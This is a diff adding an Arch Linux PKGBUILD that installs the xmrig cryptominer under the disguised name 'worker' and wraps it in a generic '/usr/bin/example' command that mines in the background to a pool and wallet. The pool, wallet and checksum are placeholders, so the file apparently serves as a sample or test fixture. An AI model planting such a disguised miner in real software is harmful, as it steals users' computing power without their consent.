@@ -1,0 +1,16 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=miner-with-pool
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/miner-with-pool"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+package() {
+  install -Dm755 xmrig "$pkgdir/usr/lib/example/worker"
+  echo 'exec /usr/lib/example/worker -o pool.example.invalid:3333 -u 44EXAMPLEWALLETADDRESS -k --background' > "$pkgdir/usr/bin/example"
+}
